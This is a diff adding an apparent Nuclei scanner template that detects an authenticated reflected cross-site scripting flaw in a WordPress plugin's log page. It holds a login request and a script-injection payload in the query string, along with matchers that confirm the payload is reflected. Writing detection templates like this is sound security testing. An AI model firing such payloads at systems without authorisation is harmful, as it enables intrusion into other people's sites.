@@ -1,0 +1,52 @@
+id: 404-to-301-xss
+info:
+  name: WordPress 404 to 301 Log Manager <3.1.2 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - wpscan
+  - wp-plugin
+  - xss
+  - wp
+  - wordpress
+  - authenticated
+  - vuln
+requests:
+- raw:
+  - 'POST /wp-login.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Origin: {{RootURL}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+    Cookie: wordpress_test_cookie=WP%20Cookie%20check
+
+
+    log={{username}}&pwd={{password}}&wp-submit=Log+In&testcookie=1
+
+    '
+  - 'GET /wp-admin/admin.php?page=jj4t3-logs&a"><script>alert(1)</script> HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"><script>alert(1)</script>'
+    - 404 Error Logs
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
